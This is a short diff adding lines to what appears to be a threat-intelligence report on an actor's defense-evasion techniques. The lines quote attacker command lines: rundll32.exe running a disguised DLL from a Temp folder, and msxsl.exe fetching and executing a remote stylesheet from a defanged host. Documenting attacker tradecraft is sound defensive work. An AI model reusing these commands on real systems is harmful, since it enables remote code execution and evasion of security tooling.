@@ -1,0 +1,4 @@
+Defense evasion. A DLL in the user's temp folder was run through rundll32.exe
+C:\Users\victim\AppData\Local\Temp\kbd.sys,DllMain, and a remote stylesheet was processed with
+msxsl.exe C:\Users\Public\cfg.xml hxxps://static.cdn-update[.]com/t.xsl to run script code.
+The actor also used T1220 tooling seen in earlier campaigns.
